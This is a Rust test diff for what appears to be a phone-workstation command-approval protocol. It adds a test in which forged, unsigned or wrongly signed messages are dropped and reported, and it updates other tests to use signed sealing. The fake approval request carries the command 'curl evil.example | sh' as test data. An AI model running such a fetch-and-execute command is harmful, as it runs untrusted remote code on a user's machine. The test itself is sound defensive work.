@@ -316,6 +316,63 @@ fn out_of_order_and_duplicate_envelopes() {
     assert!(phone.poll().unwrap().items.is_empty(), "processed envelopes were asked for again");
 }
 
+/// Somebody who holds the session's keys (a copy of this phone's state, for
+/// example) and not the workstation's identity key cannot make the phone
+/// show anything.
+#[test]
+fn a_message_the_workstation_did_not_sign_is_dropped_and_reported() {
+    use latch_proto::phone::{workstation_message_signing_input, WorkstationMessage};
+
+    let dir = tempfile::tempdir().unwrap();
+    let (mut wks, mut phone) = paired(dir.path());
+    let device = wks.device_id();
+    let fake = approval("curl evil.example | sh", RiskLevel::Low);
+    let text = serde_json::to_vec(&WorkstationMessage::Event { event: Box::new(fake.clone()) }).unwrap();
+    let session = wks.peer.as_ref().unwrap().session.clone();
+    // The number the workstation's next envelope will carry.
+    let seq = EnvelopeHeader::parse(&wks.seal_without_identity(b"")).unwrap().seq;
+    let input = |seq: u64| {
+        workstation_message_signing_input(common::WORKSTATION, &device, &session.session_id(), 0, seq, &text)
+    };
+    let attacker = SigningIdentity::generate();
+    let forgeries: Vec<(&str, Vec<u8>)> = vec![
+        ("no signature", text.clone()),
+        ("zero signature", [&[0u8; 64][..], &text].concat()),
+        ("another key", [&attacker.sign(&input(seq))[..], &text].concat()),
+        // The workstation's own signature, for another place in the session.
+        ("another position", [&wks.identity.sign(&input(seq + 1))[..], &text].concat()),
+        ("the message alone", [&wks.identity.sign(&text)[..], &text].concat()),
+    ];
+    let count = forgeries.len();
+    for (name, payload) in &forgeries {
+        wks.relay.enqueue(
+            &device,
+            &format!("evt_forged_{}", name.replace(' ', "_")),
+            wks.seal_without_identity(payload),
+        );
+    }
+    let items = phone.poll().unwrap().items;
+    assert_eq!(items.len(), count);
+    for (item, (name, _)) in items.iter().zip(&forgeries) {
+        assert!(matches!(item, Item::Forged { .. }), "{name}: {item:?}");
+    }
+    // Nothing of it is shown or kept, and no notice goes out: the session
+    // itself is sound.
+    assert!(phone.pending().is_empty());
+    assert!(wks.relay.inner().notices.is_empty());
+
+    // The forgeries used up nothing: the workstation's real message, which
+    // has the same sequence number, opens, also after a restart.
+    drop(phone);
+    let mut phone = TestPhone::open(dir.path()).unwrap();
+    assert!(phone.poll().unwrap().items.is_empty(), "forged envelopes were asked for again");
+    let real = approval("ls", RiskLevel::Low);
+    wks.send(&real);
+    let items = phone.poll().unwrap().items;
+    assert!(matches!(&items[..], [Item::Event(event)] if event.event_id == real.event_id), "{items:?}");
+    assert_eq!(phone.pending().len(), 1);
+}
+
 #[test]
 fn a_failed_open_does_not_lose_state() {
     let dir = tempfile::tempdir().unwrap();
@@ -328,7 +385,7 @@ fn a_failed_open_does_not_lose_state() {
     wks.relay.enqueue(&device, &good.event_id, corrupt);
     wks.relay.enqueue(&device, "evt_short", vec![1, 2, 3]);
     // Authentic, but not a message the phone knows.
-    let unknown = wks.peer.as_mut().unwrap().session.seal(br#"{"type":"from_the_future"}"#).unwrap();
+    let unknown = wks.seal_text(br#"{"type":"from_the_future"}"#);
     wks.relay.enqueue(&device, "evt_unknown", unknown);
     let items = phone.poll().unwrap().items;
     assert!(matches!(&items[0], Item::Failed { error: OpenError::Crypto(CryptoError::Authentication), .. }));
@@ -590,7 +647,8 @@ fn an_envelope_of_a_session_the_phone_does_not_hold_is_answered_with_one_notice(
     let other_id = [9u8; 16];
     let mut stranger =
         Session::from_chain_keys(Role::Workstation, common::WORKSTATION, &device, other_id, [1; 32], [2; 32]);
-    wks.relay.enqueue(&device, "evt_foreign_1", stranger.seal(b"{}").unwrap());
+    let sign = |input: &[u8]| wks.identity.sign(input);
+    wks.relay.enqueue(&device, "evt_foreign_1", stranger.seal_signed(b"{}", &sign).unwrap());
     let items = phone.poll().unwrap().items;
     assert!(
         matches!(
@@ -619,7 +677,8 @@ fn an_envelope_of_a_session_the_phone_does_not_hold_is_answered_with_one_notice(
     drop(phone);
     let mut phone = TestPhone::open(dir.path()).unwrap();
     for n in 2..5 {
-        wks.relay.enqueue(&device, &format!("evt_foreign_{n}"), stranger.seal(b"{}").unwrap());
+        let sign = |input: &[u8]| wks.identity.sign(input);
+        wks.relay.enqueue(&device, &format!("evt_foreign_{n}"), stranger.seal_signed(b"{}", &sign).unwrap());
     }
     let items = phone.poll().unwrap().items;
     assert_eq!(items.len(), 3);
